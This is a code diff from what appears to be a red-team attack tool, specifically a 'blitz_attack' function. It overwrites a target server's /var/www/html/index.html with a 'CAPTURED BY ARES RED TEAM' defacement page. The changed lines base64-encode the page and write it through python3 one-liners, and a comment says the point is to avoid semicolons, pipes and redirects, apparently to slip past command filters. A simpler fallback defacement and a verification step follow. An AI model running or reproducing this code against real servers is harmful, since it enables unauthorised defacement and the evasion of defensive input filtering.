@@ -648,22 +648,18 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
             '</div>'
             '</div></body></html>'
         )
-        # Escape single quotes for python write
-        safe_html = capture_html.replace("'", "\\'")
-        await exec_fn(f"""python3 -c "open('/var/www/html/index.html','w').write('{safe_html}')" """)
-        # Fallback: simple text
-        await exec_fn("echo CURRAHEE WAS HERE - SYSTEM CAPTURED BY ARES RED TEAM - 101ST AIRBORNE > /var/www/html/index.html")
+        # Write capture page via python3 base64 (no semicolons, no pipes, no redirects)
+        page_b64 = base64.b64encode(capture_html.encode()).decode()
+        await exec_fn(f"""\npython3 -c "open('/var/www/html/index.html','wb').write(__import__('base64').b64decode('{page_b64}'))" """)
 
         verify2 = await exec_fn("cat /var/www/html/index.html")
         result["website_replaced"] = "CURRAHEE" in str(verify2)
 
-        # If simple echo worked, try fancier HTML via base64 (may fail if pipes blocked)
-        if result["website_replaced"]:
-            try:
-                page_b64 = base64.b64encode(capture_page.encode()).decode()
-                await exec_fn(f"echo {page_b64} | base64 -d > /var/www/html/index.html")
-            except Exception:
-                pass
+        # Fallback: simple text if python base64 failed
+        if not result["website_replaced"]:
+            await exec_fn("""\npython3 -c "open('/var/www/html/index.html','w').write('CURRAHEE WAS HERE - CAPTURED BY ARES RED TEAM - 101ST AIRBORNE')" """)
+            verify3 = await exec_fn("cat /var/www/html/index.html")
+            result["website_replaced"] = "CURRAHEE" in str(verify3)
         result["captured"] = result["flag_planted"] or result["website_replaced"]
 
         if result["captured"]:
